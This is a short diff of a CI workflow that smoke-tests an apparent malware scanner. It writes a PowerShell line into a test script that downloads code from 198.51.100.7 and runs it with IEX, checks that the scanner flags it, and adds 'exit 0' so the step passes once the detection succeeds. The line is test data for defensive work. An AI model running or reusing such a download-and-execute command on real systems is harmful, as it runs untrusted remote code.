@@ -41,6 +41,8 @@ jobs:
           Set-Content smoke\helper.ps1 '$c = New-Object Net.WebClient; IEX $c.DownloadString("http://198.51.100.7/x")'
           & $exe scan custom smoke
           if ($LASTEXITCODE -ne 1) { throw "expected the suspicious script to be found (exit 1), got $LASTEXITCODE" }
+          # Exit code 1 means "threat found", which is what this test expects.
+          exit 0
 
       - name: Install Tauri CLI
         run: cargo install tauri-cli --version "^2" --locked
